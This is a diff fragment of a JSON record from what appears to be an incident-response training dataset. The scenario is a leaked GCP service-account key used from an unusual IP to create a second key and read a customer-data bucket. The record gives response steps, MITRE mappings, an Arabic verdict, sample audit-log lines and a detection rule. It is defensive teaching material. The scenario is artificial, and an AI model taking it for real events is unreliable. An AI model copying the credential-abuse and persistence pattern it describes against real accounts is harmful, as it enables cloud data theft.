+   ],
+   [
+    "DATA",
+    "Which objects in prod-exports were read? Notify owners."
+   ],
+   [
+    "ROOT",
+    "Remove the key from the repo; rotate secrets in history."
+   ],
+   [
+    "FIX",
+    "Move to workload identity; org policy to block key creation."
+   ],
+   [
+    "REPORT",
+    "Possible data exposure: privacy/legal."
+   ]
+  ],
+  "mitre": [
+   "T1552.001 Credentials in files",
+   "T1078.004 Cloud accounts",
+   "T1098.001 Additional cloud credentials"
+  ],
+  "lesson": "Static cloud keys are bearer secrets. Disable every key the account created, not just the leaked one.",
+  "ar": "الحكم TP: مفتاح service account قديم اتسرب في repo عام واستُخدم من IP غريب، وعمل key جديد وقرأ bucket فيه بيانات عملاء. نوقف المفتاحين، نراجع كل طلبات الحساب، ونبلّغ أصحاب البيانات.",
+  "ed": "a",
+  "cat": "Cloud & Container Incidents",
+  "tier": 2,
+  "n": 9,
+  "rawsrc": "GCP Cloud Audit Logs",
+  "raw": [
+   "12:55:00 protoPayload.methodName=storage.objects.list callerIp=198.51.100.77",
+   "12:57:10 methodName=google.iam.admin.v1.CreateServiceAccountKey"
+  ],
+  "view2": {
+   "k": "code",
+   "t": "Audit log",
+   "l": "Raw events.",
+   "win": "GCP Cloud Audit Logs",
+   "lines": [
+    "12:55:00 protoPayload.methodName=storage.objects.list callerIp=198.51.100.77",
+    "12:57:10 methodName=google.iam.admin.v1.CreateServiceAccountKey"
+   ],
+   "hl": [
+    0
+   ]
+  },
+  "sev": "HIGH",
+  "rule": "GCP-44  Service account key used from unusual IP + new key created",
+  "rel": [],
+  "ttp": [
+   [
+    "T1552.001",
+    "Credential Access",
+    "Credentials in files",
+    1
+   ],
+   [
+    "T1078.004",
+    "Initial Access",
+    "Cloud accounts",
+    1
+   ],
+   [
+    "T1098.001",
+    "Persistence",
+    "Additional cloud credentials",
+    1
+   ]
+  ],
+  "grp": "Cloud & Container Incidents",
+  "tags": [
+   "L2",
+   "GCP",
+   "Credential Access",
+   "Persistence"
+  ]
+ }
+]
